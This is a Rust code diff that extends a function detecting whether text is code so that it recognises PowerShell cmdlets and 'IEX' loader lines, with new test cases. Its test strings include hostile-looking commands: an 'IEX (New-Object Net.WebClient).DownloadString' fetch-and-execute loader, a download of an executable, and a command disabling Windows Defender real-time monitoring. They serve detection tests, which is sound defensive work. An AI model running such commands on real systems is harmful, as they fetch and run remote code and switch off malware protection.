@@ -205,7 +205,7 @@ pub(crate) fn is_code(text: &str) -> bool {
     let (mut keyword, mut command) = (false, false);
     for line in text.lines().map(str::trim_start) {
         keyword |= CODE_STARTS.iter().any(|start| line.starts_with(start));
-        command |= starts_with_command(line);
+        command |= starts_with_command(line) || starts_with_cmdlet(line);
     }
     if !keyword && !command {
         return false;
@@ -298,6 +298,50 @@ fn starts_with_command(line: &str) -> bool {
     }
 }
 
+/// The approved PowerShell verbs most scripts start with, as in `New-Object` or
+/// `Invoke-WebRequest`.
+const POWERSHELL_VERBS: [&str; 16] = [
+    "Add",
+    "ConvertFrom",
+    "ConvertTo",
+    "Export",
+    "Get",
+    "Import",
+    "Invoke",
+    "New",
+    "Out",
+    "Remove",
+    "Select",
+    "Set",
+    "Start",
+    "Stop",
+    "Test",
+    "Write",
+];
+
+/// Whether a line starts with a PowerShell cmdlet, a verb of [`POWERSHELL_VERBS`], a
+/// hyphen and a capitalised noun (`Get-ChildItem`), or with `IEX`, the alias of
+/// `Invoke-Expression` that most one-line loaders start with. Encoded PowerShell
+/// (`powershell -enc ...`) decodes to such lines.
+fn starts_with_cmdlet(line: &str) -> bool {
+    if ["IEX ", "IEX(", "iex ", "iex("]
+        .iter()
+        .any(|alias| line.starts_with(alias))
+    {
+        return true;
+    }
+    let Some((verb, rest)) = line.split_once('-') else {
+        return false;
+    };
+    let noun: String = rest
+        .chars()
+        .take_while(char::is_ascii_alphanumeric)
+        .collect();
+    POWERSHELL_VERBS.contains(&verb)
+        && noun.len() >= 3
+        && noun.starts_with(|c: char| c.is_ascii_uppercase())
+}
+
 #[cfg(test)]
 mod tests {
     use super::*;
@@ -318,6 +362,12 @@ mod tests {
             "var xhr = new XMLHttpRequest();\nxhr.open(\"GET\", \"/user/0\", true);",
             "#!/bin/bash\nfor f in *.txt; do wc -l \"$f\"; done",
             "<?php echo 'Hello World'; ?>",
+            // Encoded PowerShell decodes to cmdlets and IEX loaders
+            "IEX (New-Object Net.WebClient)",
+            "IEX (New-Object Net.WebClient).DownloadString('http://example.com/a.ps1')",
+            "Get-ChildItem C:\\Users -Recurse",
+            "Invoke-WebRequest -Uri https://example.com -OutFile a.exe",
+            "Set-MpPreference -DisableRealtimeMonitoring $true",
         ] {
             assert!(is_code(code), "{code}");
         }
@@ -343,6 +393,10 @@ mod tests {
             "git",
             // A wrong Vigenère key
             "gcc uz rdr hymsjzck",
+            "Get-together at noon",
+            "Set-up done",
+            "iexplore is old",
+            "Getting-Started guide",
         ] {
             assert!(!is_code(text), "{text}");
         }
